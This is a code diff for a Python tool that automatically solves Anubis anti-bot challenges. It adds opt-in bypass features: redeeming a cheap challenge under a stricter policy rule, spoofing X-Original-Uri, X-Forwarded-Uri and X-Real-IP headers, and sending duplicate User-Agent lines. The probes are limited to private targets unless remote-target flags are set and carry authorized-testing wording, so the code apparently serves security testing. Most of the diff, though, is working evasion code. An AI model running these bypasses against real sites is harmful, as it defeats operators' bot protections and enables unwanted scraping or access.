@@ -42,21 +42,24 @@ from __future__ import annotations
 
 import base64
 import ctypes
+import hashlib
+import http.client
 import ipaddress
 import json
 import os
 import re
 import socket
+import ssl
 import subprocess
 import sys
 import threading
 import time
 import warnings
 from html import unescape
-from dataclasses import dataclass, field
+from dataclasses import asdict, dataclass, field
 from pathlib import Path
 from typing import Any
-from urllib.parse import urljoin, urlsplit
+from urllib.parse import quote, urljoin, urlsplit
 
 import requests
 
@@ -88,6 +91,9 @@ __all__ = [
     "SolverError",
     "UnsupportedAlgorithm",
     "parse_challenge",
+    "decode_jwt_payload",
+    "TransferDowngradeResult",
+    "ProbeResult",
     "CrowdSecChallenge",
     "CrowdSecSolution",
     "CrowdSecClient",
@@ -164,7 +170,31 @@ class AnubisChallenge:
     algorithm: str
     difficulty: int
     method: str = ""
+    extensions: list[str] = field(default_factory=list)
+    policy_rule_hash: str = ""
     raw: dict = field(default_factory=dict)
+
+    @staticmethod
+    def _extract_extensions(payload: dict, chall: Any, rules: dict) -> list[str]:
+        """Read the challenge extensions from either payload spelling."""
+        sources: list[Any] = [chall, rules, payload]
+        for source in sources:
+            if not isinstance(source, dict):
+                continue
+            ext = source.get("extensions")
+            if isinstance(ext, list):
+                return [str(v) for v in ext if isinstance(v, (str, int, float))]
+        return []
+
+    @staticmethod
+    def _extract_policy_rule_hash(payload: dict, chall: Any, rules: dict) -> str:
+        for source in (chall, rules, payload):
+            if isinstance(source, dict):
+                for key in ("policyRuleHash", "policy_rule_hash", "policyRule"):
+                    value = source.get(key)
+                    if isinstance(value, str) and value:
+                        return value
+        return ""
 
     @classmethod
     def from_payload(cls, payload: dict) -> AnubisChallenge:
@@ -186,6 +216,10 @@ class AnubisChallenge:
                     algorithm=rules.get("algorithm") or "fast",
                     difficulty=int(rules.get("difficulty") or 0),
                     method=rules.get("algorithm") or "",
+                    extensions=cls._extract_extensions(payload, chall, rules),
+                    policy_rule_hash=cls._extract_policy_rule_hash(
+                        payload, chall, rules
+                    ),
                     raw=payload,
                 )
             # v1.22+: {"challenge": {"id": ..., "randomData": ...}, "rules": ...}
@@ -195,6 +229,8 @@ class AnubisChallenge:
                 algorithm=rules["algorithm"],
                 difficulty=int(rules["difficulty"]),
                 method=chall.get("method", ""),
+                extensions=cls._extract_extensions(payload, chall, rules),
+                policy_rule_hash=cls._extract_policy_rule_hash(payload, chall, rules),
                 raw=payload,
             )
         except (KeyError, TypeError, ValueError) as exc:
@@ -210,10 +246,75 @@ class Solution:
     elapsed_ms: float
     algorithm: str
     difficulty: int
+    wait_ms: float = 0.0
 
     @property
     def response_hex(self) -> str:
         return self.response
+
+
+def decode_jwt_payload(token: str) -> dict:
+    """Decode a JWT payload without verifying its signature.
+
+    Anubis's clearance cookie is an HS256 JWT. Reading its ``policyRule``,
+    ``method``, ``action`` and ``challenge`` claims is useful when checking
+    which rule a clearance was actually issued for. This deliberately does
+    not verify the signature and must not be used for authentication.
+    """
+    raw = str(token).strip()
+    if raw.startswith("Bearer "):
+        raw = raw[7:].strip()
+    parts = raw.split(".")
+    if len(parts) < 2:
+        raise ValueError("not a JWT")
+    body = parts[1]
+    body += "=" * (-len(body) % 4)
+    try:
+        data = base64.urlsafe_b64decode(body.encode("ascii"))
+        payload = json.loads(data.decode("utf-8"))
+    except (ValueError, UnicodeDecodeError) as exc:
+        raise ValueError(f"malformed JWT payload: {exc}") from exc
+    if not isinstance(payload, dict):
+        raise ValueError("JWT payload is not an object")
+    return payload
+
+
+@dataclass
+class TransferDowngradeResult:
+    """Outcome of an opt-in cross-policy challenge transfer attempt."""
+
+    accepted: bool
+    target: str
+    source: str
+    issued_algorithm: str = ""
+    issued_difficulty: int = 0
+    issued_extensions: list[str] = field(default_factory=list)
+    status: int = 0
+    policy_rule: str = ""
+    method: str = ""
+    action: str = ""
+    waited_ms: float = 0.0
+    detail: str = ""
+
+    def to_dict(self) -> dict:
+        return asdict(self)
+
+
+@dataclass
+class ProbeResult:
+    """Outcome of one opt-in policy-evasion probe."""
+
+    name: str
+    url: str
+    status: int = 0
+    challenged: bool = False
+    allowed: bool = False
+    headers: dict = field(default_factory=dict)
+    body: str = ""
+    details: dict = field(default_factory=dict)
+
+    def to_dict(self) -> dict:
+        return asdict(self)
 
 
 # ---------------------------------------------------------------------------
@@ -1634,7 +1735,7 @@ class AnubisSolver:
 
     ALGORITHMS = frozenset(
         {"fast", "slow", "sha256", "wasm-sha256", "argon2id", "hashx", "tensor",
-         "tensor-v", "meatrider"}
+         "tensor-v", "meatrider", "metarefresh", "preact"}
     )
 
     def __init__(
@@ -2055,6 +2156,29 @@ class AnubisSolver:
             )
         elif algorithm == "tensor-v":
             return self.solve_tensor_v(challenge)
+        elif algorithm == "metarefresh":
+            # No proof of work: the server checks elapsedTime against
+            # difficulty * 800 ms. The client performs the wait.
+            return Solution(
+                nonce=0,
+                response="",
+                elapsed_ms=0.0,
+                algorithm=algorithm,
+                difficulty=difficulty,
+                wait_ms=difficulty * 800.0 + 200.0,
+            )
+        elif algorithm == "preact":
+            # Echo SHA-256(randomData) as `result=` after a server-side
+            # delay of difficulty * 100 ms.
+            response = self.sha256_hex(challenge.random_data.encode("utf-8"))
+            return Solution(
+                nonce=0,
+                response=response,
+                elapsed_ms=0.0,
+                algorithm=algorithm,
+                difficulty=difficulty,
+                wait_ms=difficulty * 100.0 + 100.0,
+            )
         else:
             raise UnsupportedAlgorithm(f"unknown challenge algorithm {algorithm!r}")
 
@@ -2132,6 +2256,8 @@ class AnubisSolver:
 CHALLENGE_PATH = "/.within.website/x/cmd/anubis/api/pass-challenge"
 AUDIT_PATH = "/.within.website/x/cmd/anubis/api/audit-tensor"
 MAKE_CHALLENGE_PATH = "/.within.website/x/cmd/anubis/api/make-challenge"
+CHECK_PATH = "/.within.website/x/cmd/anubis/api/check"
+CSS_LOAD_PATH = "/.within.website/x/cmd/anubis/ext/css-load"
 
 # CVE-2026-62314: paths covered by the shipped
 # (data)/common/keep-internet-working.yaml ALLOW rules.
@@ -2164,6 +2290,56 @@ def make_session(
     return CurlCffiSession(impersonate=impersonate, **kwargs)
 
 
+def raw_http_request(
+    url: str,
+    header_pairs: list[tuple[str, str]],
+    *,
+    method: str = "GET",
+    timeout: float = 30.0,
+) -> tuple[int, list[tuple[str, str]], str]:
+    """Send one HTTP request with exact, possibly repeated header lines.
+
+    ``requests`` collapses repeated headers in its dict interface; the
+    duplicate-User-Agent probe needs two literal ``User-Agent`` lines. Returns
+    ``(status, headers_as_pairs, body_text)``. Cookies are not managed here.
+    """
+    parts = urlsplit(url)
+    if parts.scheme not in ("http", "https") or not parts.hostname:
+        raise ValueError(f"not an HTTP(S) URL: {url!r}")
+    port = parts.port or (443 if parts.scheme == "https" else 80)
+    target = parts.path or "/"
+    if parts.query:
+        target += "?" + parts.query
+    if parts.scheme == "https":
+        conn: http.client.HTTPConnection = http.client.HTTPSConnection(
+            parts.hostname,
+            port,
+            timeout=timeout,
+            context=ssl.create_default_context(),
+        )
+    else:
+        conn = http.client.HTTPConnection(parts.hostname, port, timeout=timeout)
+    try:
+        conn.putrequest(method, target, skip_host=True, skip_accept_encoding=True)
+        names = {k.lower() for k, _ in header_pairs}
+        if "host" not in names:
+            conn.putheader("Host", parts.netloc)
+        if "accept-encoding" not in names:
+            conn.putheader("Accept-Encoding", "identity")
+        for name, value in header_pairs:
+            conn.putheader(name, value)
+        conn.endheaders()
+        resp = conn.getresponse()
+        body = resp.read()
+        return (
+            resp.status,
+            [(k, v) for k, v in resp.getheaders()],
+            body.decode("utf-8", errors="replace"),
+        )
+    finally:
+        conn.close()
+
+
 class AnubisClient:
     """A requests-compatible session that transparently solves Anubis challenges.
 
@@ -2194,6 +2370,12 @@ class AnubisClient:
         cve_paths: tuple[str, ...] = CVE_62314_PROBE_PATHS,
         impersonate: str | None = None,
         allow_remote_cve: bool = False,
+        x_real_ip: str | None = "127.0.0.1",
+        use_downgrade: bool = False,
+        allow_remote_downgrade: bool = False,
+        use_probes: bool = False,
+        allow_remote_probes: bool = False,
+        check_path: str = CHECK_PATH,
         verify_gpu: bool = True,
         verify_tpu: bool | None = None,
     ) -> None:
@@ -2212,7 +2394,8 @@ class AnubisClient:
         # Anubis before ~1.20 refuses requests without X-Real-IP (it is meant
         # to run behind a reverse proxy that sets it). Newer versions derive
         # it from the connection when -use-remote-address is set.
-        self.session.headers.setdefault("X-Real-IP", "127.0.0.1")
+        if x_real_ip is not None:
+            self.session.headers.setdefault("X-Real-IP", str(x_real_ip))
         self.timeout = timeout
         self.max_attempts = max_attempts
         self.solver = solver or AnubisSolver(
@@ -2224,7 +2407,13 @@ class AnubisClient:
         self.cve_paths = cve_paths
         self.allow_remote_cve = allow_remote_cve
         self.cve_bypasses = 0
-        self._cve_target_ok: bool | None = None
+        self.x_real_ip = x_real_ip
+        self.use_downgrade = use_downgrade
+        self.allow_remote_downgrade = allow_remote_downgrade
+        self.use_probes = use_probes
+        self.allow_remote_probes = allow_remote_probes
+        self.check_path = check_path
+        self._target_ok: dict[str, bool] = {}
 
     def close(self) -> None:
         """Release the underlying HTTP session."""
@@ -2294,12 +2483,12 @@ class AnubisClient:
             difficulty=difficulty,
         )
 
-    def _cve_target_allowed(self) -> bool:
+    def _target_allowed(self, cache_key: str, allow_remote: bool) -> bool:
         """Only loopback/private targets unless the caller opted in."""
-        if self.allow_remote_cve:
+        if allow_remote:
             return True
-        if self._cve_target_ok is not None:
-            return self._cve_target_ok
+        if cache_key in self._target_ok:
+            return self._target_ok[cache_key]
         parsed = urlsplit(self.base_url)
         host = parsed.hostname
         if host is None and "://" not in self.base_url:
@@ -2314,8 +2503,129 @@ class AnubisClient:
                     break
         except (OSError, ValueError):
             ok = False
-        self._cve_target_ok = ok
+        self._target_ok[cache_key] = ok
         return ok
+
+    def _cve_target_allowed(self) -> bool:
+        return self._target_allowed("cve", self.allow_remote_cve)
+
+    def _require_opt_in_target(
+        self, feature: str, enabled: bool, allow_remote: bool
+    ) -> None:
+        if not enabled:
+            raise SolverError(
+                f"{feature} is an opt-in policy-evasion probe; enable it with "
+                f"use_*=True (or the matching CLI flag) and only use it on "
+                "systems you are authorized to test"
+            )
+        if not self._target_allowed(feature, allow_remote):
+            raise SolverError(
+                f"{feature} is restricted to loopback/private targets; "
+                "pass the matching allow_remote_*=True flag to override"
+            )
+
+    def _is_challenge_parts(self, status: int, ctype: str, text: str) -> bool:
+        if "html" not in ctype.lower() and "html" not in text[:200].lower():
+            return False
+        if 'id="anubis_challenge"' in text:
+            return True
+        if status in (200, 401, 403) and "anubis" in text:
+            return (
+                "/.within.website/x/cmd/anubis/static/js/main.mjs" in text
+                or 'id="anubis_version"' in text
+            )
+        return False
+
+    def _auth_cookie_claims(self, resp: Any | None = None) -> dict:
+        """Decode the Anubis clearance JWT from the session/response cookies."""
+        candidates: list[tuple[str, str]] = []
+        try:
+            for c in self.session.cookies:
+                candidates.append((c.name, c.value))
+        except AttributeError:
+            pass
+        if resp is not None:
+            try:
+                for c in resp.cookies:
+                    candidates.append((c.name, c.value))
+            except AttributeError:
+                pass
+        for name, value in candidates:
+            low = name.lower()
+            if "anubis-auth" in low or (
+                "auth" in low and "verification" not in low
+            ):
+                try:
+                    return decode_jwt_payload(value)
+                except ValueError:
+                    continue
+        return {}
+
+    def _run_extensions(self, challenge: AnubisChallenge) -> None:
+        """Satisfy challenge extensions the page/rule requires."""
+        for name in challenge.extensions:
+            if name == "css-load":
+                if not challenge.id:
+                    raise ChallengeError(
+                        "css-load extension requires a challenge id"
+                    )
+                url = self._abs(
+                    f"{CSS_LOAD_PATH}/{quote(challenge.id, safe='')}"
+                )
+                try:
+                    resp = self.session.get(url, timeout=self.timeout)
+                except REQUEST_ERRORS as exc:
+                    raise ChallengeError(
+                        f"css-load preflight failed: {exc}"
+                    ) from exc
+                if resp.status_code >= 400:
+                    raise ChallengeError(
+                        f"css-load preflight rejected ({resp.status_code})"
+                    )
+            else:
+                warnings.warn(
+                    f"unknown Anubis challenge extension {name!r}; not performed",
+                    stacklevel=3,
+                )
+
+    def _pass_params(
+        self,
+        challenge: AnubisChallenge,
+        solution: Solution,
+        redir: str,
+        elapsed_ms: float | None = None,
+    ) -> dict:
+        if challenge.algorithm == "metarefresh":
+            elapsed = (
+                solution.wait_ms if elapsed_ms is None else elapsed_ms
+            )
+            params = {
+                "challenge": challenge.random_data,
+                "redir": redir,
+                "elapsedTime": f"{elapsed:.0f}",
+            }
+        elif challenge.algorithm == "preact":
+            elapsed = (
+                solution.wait_ms if elapsed_ms is None else elapsed_ms
+            )
+            params = {
+                "result": solution.response,
+                "redir": redir,
+                "elapsedTime": f"{elapsed:.0f}",
+            }
+        else:
+            elapsed = (
+                solution.elapsed_ms if elapsed_ms is None else elapsed_ms
+            )
+            params = {
+                "response": solution.response,
+                "nonce": str(solution.nonce),
+                "redir": redir,
+                "elapsedTime": f"{elapsed:.3f}",
+            }
+        if challenge.id:
+            params["id"] = challenge.id
+        return params
 
     def _try_cve_bypass(self, url: str, **kwargs: Any) -> requests.Response | None:
         """CVE-2026-62314: match a shipped ALLOW rule via X-Original-URI.
@@ -2383,14 +2693,12 @@ class AnubisClient:
                 )
             return solution
 
-        params = {
-            "response": solution.response,
-            "nonce": str(solution.nonce),
-            "redir": url,
-            "elapsedTime": f"{solution.elapsed_ms:.3f}",
-        }
-        if challenge.id:
-            params["id"] = challenge.id
+        # The css-load extension must be fetched before pass-challenge. Do it
+        # before the time-based wait so the elapsedTime includes it.
+        self._run_extensions(challenge)
+        if solution.wait_ms > 0:
+            time.sleep(solution.wait_ms / 1000.0)
+        params = self._pass_params(challenge, solution, url)
 
         # Do not follow the 302 here: the auth cookie is set on this response,
         # and re-requesting the original URL gives us the body.
@@ -2401,6 +2709,348 @@ class AnubisClient:
             allow_redirects=False,
         )
         return solution
+
+    # -- opt-in policy-evasion features -----------------------------------
+    def try_transfer_downgrade(
+        self,
+        source_path: str,
+        target_path: str,
+        *,
+        target_difficulty: int | None = None,
+        wait_ms: float | None = None,
+        headers: dict | None = None,
+    ) -> TransferDowngradeResult:
+        """Opt-in: redeem a cheap challenge against a different policy rule.
+
+        Anubis v1.29.x commit 30a361ca validates a stored challenge with the
+        method/extensions it was issued under, but mints the clearance JWT
+        under the target rule's hash. This issues a challenge from
+        ``source_path`` (typically a cheap ``metarefresh`` rule), waits, and
+        submits ``pass-challenge`` with ``redir=target_path``.
+        """
+        self._require_opt_in_target(
+            "downgrade", self.use_downgrade, self.allow_remote_downgrade
+        )
+        source_url = self._abs(source_path)
+        target = target_path
+        result = TransferDowngradeResult(
+            accepted=False, target=target, source=source_path
+        )
+        try:
+            src = self.session.get(
+                source_url, headers=headers, timeout=self.timeout
+            )
+        except REQUEST_ERRORS as exc:
+            result.detail = f"source request failed: {exc}"
+            return result
+        challenge = parse_challenge(src.text)
+        if challenge is None:
+            result.status = src.status_code
+            result.detail = "source path did not serve an Anubis challenge"
+            return result
+        result.issued_algorithm = challenge.algorithm
+        result.issued_difficulty = challenge.difficulty
+        result.issued_extensions = list(challenge.extensions)
+        try:
+            solution = self.solver.solve(challenge)
+        except (ChallengeError, SolverError) as exc:
+            result.detail = f"cannot solve source challenge: {exc}"
+            return result
+        self.solutions.append(solution)
+        try:
+            self._run_extensions(challenge)
+        except ChallengeError as exc:
+            result.detail = str(exc)
+            return result
+
+        if wait_ms is not None:
+            wait = max(0.0, float(wait_ms))
+        elif challenge.algorithm == "metarefresh":
+            target_diff = max(
+                challenge.difficulty,
+                int(target_difficulty)
+                if target_difficulty is not None
+                else challenge.difficulty,
+            )
+            wait = target_diff * 800.0 + 200.0
+        elif challenge.algorithm == "preact":
+            target_diff = max(
+                challenge.difficulty,
+                int(target_difficulty)
+                if target_difficulty is not None
+                else challenge.difficulty,
+            )
+            wait = target_diff * 100.0 + 100.0
+        else:
+            wait = solution.wait_ms
+        if wait > 0:
+            time.sleep(wait / 1000.0)
+        result.waited_ms = wait
+
+        params = self._pass_params(
+            challenge, solution, target, elapsed_ms=wait
+        )
+        try:
+            pass_resp = self.session.get(
+                self._abs(CHALLENGE_PATH),
+                params=params,
+                timeout=self.timeout,
+                allow_redirects=False,
+            )
+        except REQUEST_ERRORS as exc:
+            result.detail = f"pass-challenge request failed: {exc}"
+            return result
+        result.status = pass_resp.status_code
+        claims = self._auth_cookie_claims(pass_resp)
+        if claims:
+            result.policy_rule = str(claims.get("policyRule", ""))
+            result.method = str(claims.get("method", ""))
+            result.action = str(claims.get("action", ""))
+        accepted = pass_resp.status_code in (200, 201, 203, 204, 302, 303)
+        if accepted and self._is_challenge(pass_resp, pass_resp.text):
+            accepted = False
+        result.accepted = accepted
+        if accepted:
+            result.detail = "challenge transferred across policy rules"
+        else:
+            result.detail = (
+                f"target rejected the transferred challenge "
+                f"(HTTP {pass_resp.status_code})"
+            )
+        return result
+
+    def probe_subrequest_spoof(
+        self,
+        real_uri: str,
+        decoy_uri: str,
+        *,
+        headers: dict | None = None,
+    ) -> ProbeResult:
+        """Opt-in: test subrequest-mode X-Original-Uri trust (Finding A)."""
+        self._require_opt_in_target(
+            "probes", self.use_probes, self.allow_remote_probes
+        )
+        url = self._abs(self.check_path)
+        send_headers = {
+            **(headers or {}),
+            "X-Forwarded-Uri": real_uri,
+            "X-Original-Uri": decoy_uri,
+        }
+        try:
+            resp = self.session.get(
+                url, headers=send_headers, timeout=self.timeout
+            )
+        except REQUEST_ERRORS as exc:
+            return ProbeResult(
+                name="subrequest_spoof",
+                url=url,
+                details={"real_uri": real_uri, "decoy_uri": decoy_uri},
+                body=f"request failed: {exc}",
+            )
+        challenged = self._is_challenge(resp, resp.text)
+        allowed = resp.status_code < 400 and not challenged
+        return ProbeResult(
+            name="subrequest_spoof",
+            url=url,
+            status=resp.status_code,
+            challenged=challenged,
+            allowed=allowed,
+            headers=dict(resp.headers),
+            body=resp.text[:2000],
+            details={
+                "real_uri": real_uri,
+                "decoy_uri": decoy_uri,
+                "check_request_query": "",
+            },
+        )
+
+    def probe_subrequest_query(
+        self,
+        protected_uri: str,
+        *,
+        headers: dict | None = None,
+    ) -> ProbeResult:
+        """Opt-in: test whether CEL `query` ignores the forwarded URI (Finding E)."""
+        self._require_opt_in_target(
+            "probes", self.use_probes, self.allow_remote_probes
+        )
+        url = self._abs(self.check_path)
+        send_headers = {
+            **(headers or {}),
+            "X-Forwarded-Uri": protected_uri,
+        }
+        try:
+            resp = self.session.get(
+                url, headers=send_headers, timeout=self.timeout
+            )
+        except REQUEST_ERRORS as exc:
+            return ProbeResult(
+                name="subrequest_query",
+                url=url,
+                details={"forwarded_uri": protected_uri},
+                body=f"request failed: {exc}",
+            )
+        challenged = self._is_challenge(resp, resp.text)
+        allowed = resp.status_code < 400 and not challenged
+        return ProbeResult(
+            name="subrequest_query",
+            url=url,
+            status=resp.status_code,
+            challenged=challenged,
+            allowed=allowed,
+            headers=dict(resp.headers),
+            body=resp.text[:2000],
+            details={
+                "forwarded_uri": protected_uri,
+                "check_request_query": urlsplit(url).query,
+            },
+        )
+
+    def probe_duplicate_user_agent(
+        self,
+        path: str,
+        second_ua: str = "EvilBot",
+        *,
+        first_ua: str | None = None,
+        headers: dict | None = None,
+    ) -> ProbeResult:
+        """Opt-in: send two literal User-Agent lines (Finding B)."""
+        self._require_opt_in_target(
+            "probes", self.use_probes, self.allow_remote_probes
+        )
+        url = self._abs(path)
+        first = first_ua or str(
+            self.session.headers.get("User-Agent", "Mozilla/5.0")
+        )
+        pairs: list[tuple[str, str]] = [
+            ("User-Agent", first),
+            ("User-Agent", second_ua),
+        ]
+        if self.x_real_ip is not None:
+            pairs.append(("X-Real-IP", str(self.x_real_ip)))
+        cookie = "; ".join(f"{c.name}={c.value}" for c in self.session.cookies)
+        if cookie:
+            pairs.append(("Cookie", cookie))
+        for k, v in (headers or {}).items():
+            pairs.append((str(k), str(v)))
+        try:
+            status, resp_headers, body = raw_http_request(
+                url, pairs, timeout=self.timeout
+            )
+        except (OSError, ValueError, http.client.HTTPException) as exc:
+            return ProbeResult(
+                name="duplicate_user_agent",
+                url=url,
+                details={"first": first, "second": second_ua},
+                body=f"request failed: {exc}",
+            )
+        ctype = ""
+        for k, v in resp_headers:
+            if k.lower() == "content-type":
+                ctype = v
+                break
+        challenged = self._is_challenge_parts(status, ctype, body)
+        return ProbeResult(
+            name="duplicate_user_agent",
+            url=url,
+            status=status,
+            challenged=challenged,
+            allowed=status < 400 and not challenged,
+            headers={k: v for k, v in resp_headers},
+            body=body[:2000],
+            details={"first_user_agent": first, "second_user_agent": second_ua},
+        )
+
+    def probe_og_prefetch(
+        self,
+        path: str,
+        *,
+        forwarded_host: str | None = None,
+        headers: dict | None = None,
+    ) -> ProbeResult:
+        """Opt-in: check whether OG metadata is rendered on the challenge (Finding D)."""
+        self._require_opt_in_target(
+            "probes", self.use_probes, self.allow_remote_probes
+        )
+        url = self._abs(path)
+        send_headers = dict(headers or {})
+        if forwarded_host:
+            send_headers["Host"] = forwarded_host
+            send_headers.setdefault("X-Forwarded-Host", forwarded_host)
+        try:
+            resp = self.session.get(
+                url, headers=send_headers, timeout=self.timeout
+            )
+        except REQUEST_ERRORS as exc:
+            return ProbeResult(
+                name="og_prefetch",
+                url=url,
+                details={"forwarded_host": forwarded_host},
+                body=f"request failed: {exc}",
+            )
+        og: dict[str, str] = {}
+        for match in re.finditer(
+            r"<meta[^>]+(?:property|name)\s*=\s*[\"'](og:[^\"']+)[\"'][^>]*>",
+            resp.text,
+            re.I,
+        ):
+            tag = match.group(0)
+            cm = re.search(
+                r"content\s*=\s*[\"']([^\"']*)[\"']", tag, re.I
+            )
+            if cm:
+                og[match.group(1)] = cm.group(1)
+        challenged = self._is_challenge(resp, resp.text)
+        return ProbeResult(
+            name="og_prefetch",
+            url=url,
+            status=resp.status_code,
+            challenged=challenged,
+            allowed=resp.status_code < 400 and not challenged,
+            headers=dict(resp.headers),
+            body=resp.text[:2000],
+            details={
+                "forwarded_host": forwarded_host,
+                "og_tags": og,
+                "og_prefetch_visible": bool(og),
+            },
+        )
+
+    def probe_x_real_ip(
+        self,
+        path: str,
+        spoof_ip: str,
+        *,
+        headers: dict | None = None,
+    ) -> ProbeResult:
+        """Opt-in: check whether an attacker-supplied X-Real-IP is honored (Finding C)."""
+        self._require_opt_in_target(
+            "probes", self.use_probes, self.allow_remote_probes
+        )
+        url = self._abs(path)
+        send_headers = {**(headers or {}), "X-Real-IP": spoof_ip}
+        try:
+            resp = self.session.get(
+                url, headers=send_headers, timeout=self.timeout
+            )
+        except REQUEST_ERRORS as exc:
+            return ProbeResult(
+                name="x_real_ip",
+                url=url,
+                details={"spoof_ip": spoof_ip},
+                body=f"request failed: {exc}",
+            )
+        challenged = self._is_challenge(resp, resp.text)
+        return ProbeResult(
+            name="x_real_ip",
+            url=url,
+            status=resp.status_code,
+            challenged=challenged,
+            allowed=resp.status_code < 400 and not challenged,
+            headers=dict(resp.headers),
+            body=resp.text[:2000],
+            details={"spoof_ip": spoof_ip},
+        )
 
     # -- public API -------------------------------------------------------
     def get(self, path: str = "/", **kwargs: Any) -> requests.Response:
@@ -3250,6 +3900,86 @@ def _main(argv: list[str]) -> int:
         help="allow the CVE bypass against non-loopback targets",
     )
     parser.add_argument(
+        "--x-real-ip",
+        default="127.0.0.1",
+        help="value for the X-Real-IP header (plain IP, or 'none' to omit)",
+    )
+    parser.add_argument(
+        "--transfer-downgrade",
+        metavar="SOURCE",
+        default=None,
+        help=(
+            "opt-in: issue a challenge at SOURCE and redeem it against the "
+            "URL target (Anubis v1.29.x policy-rule binding downgrade)"
+        ),
+    )
+    parser.add_argument(
+        "--target-difficulty",
+        type=int,
+        default=None,
+        help="target rule difficulty for --transfer-downgrade's time wait",
+    )
+    parser.add_argument(
+        "--wait-ms",
+        type=float,
+        default=None,
+        help="explicit wait in milliseconds for --transfer-downgrade",
+    )
+    parser.add_argument(
+        "--allow-remote-downgrade",
+        action="store_true",
+        help="allow --transfer-downgrade against non-loopback targets",
+    )
+    parser.add_argument(
+        "--subrequest-spoof",
+        metavar="DECOY",
+        default=None,
+        help=(
+            "opt-in: subrequest-mode probe; URL is the real protected path, "
+            "DECOY is sent as X-Original-Uri (Finding A)"
+        ),
+    )
+    parser.add_argument(
+        "--subrequest-query",
+        action="store_true",
+        help=(
+            "opt-in: subrequest-mode probe; URL with query is sent as "
+            "X-Forwarded-Uri to the fixed check endpoint (Finding E)"
+        ),
+    )
+    parser.add_argument(
+        "--dup-ua",
+        metavar="SECOND_UA",
+        default=None,
+        help=(
+            "opt-in: send two literal User-Agent header lines (Finding B)"
+        ),
+    )
+    parser.add_argument(
+        "--probe-og",
+        nargs="?",
+        const="",
+        default=None,
+        metavar="HOST",
+        help="opt-in: fetch URL without solving and report OG metadata (Finding D)",
+    )
+    parser.add_argument(
+        "--probe-x-real-ip",
+        metavar="IP",
+        default=None,
+        help="opt-in: fetch URL with a spoofed X-Real-IP and report the decision (Finding C)",
+    )
+    parser.add_argument(
+        "--allow-remote-probes",
+        action="store_true",
+        help="allow opt-in probes against non-loopback targets",
+    )
+    parser.add_argument(
+        "--json",
+        action="store_true",
+        help="print probe/transfer results as JSON",
+    )
+    parser.add_argument(
         "--no-verify-gpu",
         action="store_true",
         help="skip the CPU re-check of GPU hits (benchmarking only)",
@@ -3341,17 +4071,88 @@ def _main(argv: list[str]) -> int:
         print(f"{MCAPTCHA_TOKEN_FIELD}={solution.token}")
         return 0
 
+    x_real_ip = None if args.x_real_ip.lower() == "none" else args.x_real_ip
+    use_probe_flag = any(
+        [
+            args.subrequest_spoof is not None,
+            args.subrequest_query,
+            args.dup_ua is not None,
+            args.probe_og is not None,
+            args.probe_x_real_ip is not None,
+        ]
+    )
+    parsed_url = urlsplit(args.url)
+    probe_mode = args.transfer_downgrade is not None or use_probe_flag
+    client_base = (
+        f"{parsed_url.scheme}://{parsed_url.netloc}"
+        if probe_mode and parsed_url.scheme and parsed_url.netloc
+        else args.url
+    )
     client = AnubisClient(
-        args.url,
+        client_base,
         lib_path=args.lib,
         threads=args.threads,
         timeout=args.timeout,
         use_cve=args.cve,
         allow_remote_cve=args.allow_remote_cve,
+        x_real_ip=x_real_ip,
+        use_downgrade=args.transfer_downgrade is not None,
+        allow_remote_downgrade=args.allow_remote_downgrade,
+        use_probes=use_probe_flag,
+        allow_remote_probes=args.allow_remote_probes,
         impersonate=args.impersonate,
         verify_gpu=not args.no_verify_gpu,
         verify_tpu=False if args.no_verify_tpu else None,
     )
+    if probe_mode:
+        parsed = parsed_url
+        target_path = (
+            (parsed.path or "/") + (("?" + parsed.query) if parsed.query else "")
+            if parsed.scheme
+            else args.url
+        )
+        try:
+            if args.transfer_downgrade is not None:
+                report = client.try_transfer_downgrade(
+                    args.transfer_downgrade,
+                    target_path,
+                    target_difficulty=args.target_difficulty,
+                    wait_ms=args.wait_ms,
+                )
+            elif args.subrequest_spoof is not None:
+                report = client.probe_subrequest_spoof(
+                    target_path, args.subrequest_spoof
+                )
+            elif args.subrequest_query:
+                report = client.probe_subrequest_query(target_path)
+            elif args.dup_ua is not None:
+                report = client.probe_duplicate_user_agent(
+                    target_path, args.dup_ua
+                )
+            elif args.probe_og is not None:
+                report = client.probe_og_prefetch(
+                    target_path,
+                    forwarded_host=args.probe_og or None,
+                )
+            else:
+                report = client.probe_x_real_ip(
+                    target_path, args.probe_x_real_ip
+                )
+        except SolverError as exc:
+            print(f"error: {exc}", file=sys.stderr)
+            return 2
+        if args.json:
+            print(json.dumps(report.to_dict(), indent=2, sort_keys=True))
+        else:
+            for key, value in report.to_dict().items():
+                if key == "body":
+                    continue
+                print(f"{key}: {value}")
+            if getattr(report, "body", ""):
+                print("body:", report.body[:500])
+        if isinstance(report, TransferDowngradeResult):
+            return 0 if report.accepted else 1
+        return 0
     resp = client.get("/")
     if client.cve_bypasses:
         print("bypassed via CVE-2026-62314 (X-Original-URI); no proof-of-work run")
